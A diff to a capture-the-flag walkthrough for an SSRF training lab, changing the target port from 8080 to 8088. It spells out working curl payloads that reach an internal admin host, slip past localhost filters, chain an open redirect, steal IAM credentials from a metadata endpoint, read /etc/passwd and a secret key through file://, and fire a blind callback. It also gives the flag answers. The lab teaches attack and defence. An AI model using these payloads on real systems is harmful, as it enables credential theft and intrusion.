@@ -1,6 +1,6 @@
 # Lab 02 — Full Walkthrough (SPOILERS)
 
-Complete solution for all seven SSRF missions. Target: `http://127.0.0.1:8080`.
+Complete solution for all seven SSRF missions. Target: `http://127.0.0.1:8088`.
 Commands use the Docker hostnames (`internal-admin`, `metadata.internal`,
 `cdn.vaultline.local`, `collaborator`); in no-Docker mode they resolve the same.
 `-G --data-urlencode` lets curl encode the payload for you.
@@ -20,7 +20,7 @@ Four tools all fetch a URL server-side:
 
 A normal request behaves like a URL fetcher:
 ```bash
-curl -s 'http://127.0.0.1:8080/fetch.php?url=https://example.com/'
+curl -s 'http://127.0.0.1:8088/fetch.php?url=https://example.com/'
 ```
 
 ---
@@ -31,7 +31,7 @@ curl -s 'http://127.0.0.1:8080/fetch.php?url=https://example.com/'
 the server request it — then the request *originates from 127.0.0.1*:
 
 ```bash
-curl -s -G 'http://127.0.0.1:8080/fetch.php' --data-urlencode 'url=http://127.0.0.1/admin.php'
+curl -s -G 'http://127.0.0.1:8088/fetch.php' --data-urlencode 'url=http://127.0.0.1/admin.php'
 ```
 > In Docker the app is on port 80 inside the container, so `http://127.0.0.1/admin.php`.
 
@@ -43,7 +43,7 @@ curl -s -G 'http://127.0.0.1:8080/fetch.php' --data-urlencode 'url=http://127.0.
 
 `internal-admin` is on the VPC but never published. Reach it through the server:
 ```bash
-curl -s -G 'http://127.0.0.1:8080/fetch.php' --data-urlencode 'url=http://internal-admin:8080/'
+curl -s -G 'http://127.0.0.1:8088/fetch.php' --data-urlencode 'url=http://internal-admin:8080/'
 ```
 **`AWPL{ssrf_r34ch3d_1nt3rn4l_b4ck3nd}`**
 
@@ -59,11 +59,11 @@ Network sweep (Johan's "scan the internal network"): internal hosts live in
 
 ```bash
 # decimal form of 127.0.0.1
-curl -s -G 'http://127.0.0.1:8080/preview.php' --data-urlencode 'url=http://2130706433/metrics.php'
+curl -s -G 'http://127.0.0.1:8088/preview.php' --data-urlencode 'url=http://2130706433/metrics.php'
 # short form
-curl -s -G 'http://127.0.0.1:8080/preview.php' --data-urlencode 'url=http://127.1/metrics.php'
+curl -s -G 'http://127.0.0.1:8088/preview.php' --data-urlencode 'url=http://127.1/metrics.php'
 # 0.0.0.0 also routes to local on Linux
-curl -s -G 'http://127.0.0.1:8080/preview.php' --data-urlencode 'url=http://0.0.0.0/metrics.php'
+curl -s -G 'http://127.0.0.1:8088/preview.php' --data-urlencode 'url=http://0.0.0.0/metrics.php'
 ```
 > Add `:80` is implicit in Docker; in the local php-test the port was `:8080`.
 
@@ -82,7 +82,7 @@ redirects, and `cdn.vaultline.local/go.php?next=` is an open redirect. Chain the
 to reach `internal-admin:8080/vault`:
 
 ```bash
-curl -s -G 'http://127.0.0.1:8080/import.php' \
+curl -s -G 'http://127.0.0.1:8088/import.php' \
   --data-urlencode 'url=http://cdn.vaultline.local/go.php?next=http://internal-admin:8080/vault'
 ```
 The whitelist sees `cdn.vaultline.local` (passes); `go.php` returns `302 Location:
@@ -104,7 +104,7 @@ The instance can read its own metadata service. Johan's slide: AWS exposes it at
 `metadata.internal`. Steal the IAM credentials:
 
 ```bash
-curl -s -G 'http://127.0.0.1:8080/fetch.php' \
+curl -s -G 'http://127.0.0.1:8088/fetch.php' \
   --data-urlencode 'url=http://metadata.internal/latest/meta-data/iam/security-credentials/vaultline-role'
 ```
 You get JSON with `AccessKeyId` / `SecretAccessKey` / `Token` (fake) and:
@@ -124,8 +124,8 @@ headers or use PUT, so IMDSv2 blocks this exact attack.
 
 `file_get_contents` honours non-HTTP schemes. Read a secret off disk:
 ```bash
-curl -s -G 'http://127.0.0.1:8080/fetch.php' --data-urlencode 'url=file:///opt/vaultline/secret.key'
-curl -s -G 'http://127.0.0.1:8080/fetch.php' --data-urlencode 'url=file:///etc/passwd'
+curl -s -G 'http://127.0.0.1:8088/fetch.php' --data-urlencode 'url=file:///opt/vaultline/secret.key'
+curl -s -G 'http://127.0.0.1:8088/fetch.php' --data-urlencode 'url=file:///etc/passwd'
 ```
 **`AWPL{f1l3_sch3m3_r34ds_l0c4l_s3cr3ts}`** (Johan's slide leaked an RSA key the same way.)
 
@@ -137,7 +137,7 @@ curl -s -G 'http://127.0.0.1:8080/fetch.php' --data-urlencode 'url=file:///etc/p
 callback to the collaborator:
 
 ```bash
-curl -s 'http://127.0.0.1:8080/monitor.php' --data-urlencode 'url=http://collaborator:9001/pinged'
+curl -s 'http://127.0.0.1:8088/monitor.php' --data-urlencode 'url=http://collaborator:9001/pinged'
 docker compose logs collaborator | tail -3
 ```
 The callback log shows the monitor's request — **including its User-Agent**, which
